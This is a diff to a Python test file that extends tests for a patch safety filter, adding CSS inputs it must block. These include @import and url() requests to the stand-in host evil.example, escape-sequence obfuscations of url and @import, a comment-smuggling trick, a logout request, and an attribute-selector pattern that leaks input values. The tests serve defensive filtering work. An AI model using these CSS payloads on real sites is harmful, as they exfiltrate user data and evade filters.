@@ -241,13 +241,25 @@ def test_safety_filter_blocks_bypass_tricks(js: str):
     assert validate_patch_safety("", js)[0] is False
 
 
-@pytest.mark.parametrize("css", ['@import "https://evil.example/x.css";', "a { background: url(//evil.example/x) }"])
+@pytest.mark.parametrize(
+    "css",
+    [
+        '@import "https://evil.example/x.css";',
+        "a { background: url(//evil.example/x) }",
+        'input[value^="a"] { background: image-set("https://evil.example/a" 1x) }',
+        'a { background: url("\\68ttps://evil.example/x") }',
+        "a { background: u\\72l(https://evil.example/x) }",
+        '@\\69mport "https://evil.example/x.css";',
+        "a { background: url(/logout) }",
+        'a::after { content: "/*" } a { background: url(//evil.example/x) } b::after { content: "*/" }',
+    ],
+)
 def test_safety_filter_blocks_external_css(css: str):
     assert validate_patch_safety(css, "")[0] is False
 
 
 def test_safety_filter_allows_a_normal_accessibility_patch():
-    css = '.menu:focus-within .panel { display: block } .chip { background: url("data:image/svg+xml,%3Csvg/%3E") }'
+    css = '.free::after { content: "\\2713 free" } .menu:focus-within .panel { display: block } .chip { background: url("data:image/svg+xml,%3Csvg/%3E") }'
     js = """
     // Name the close button and support the keyboard
     const btn = document.querySelector("#close");
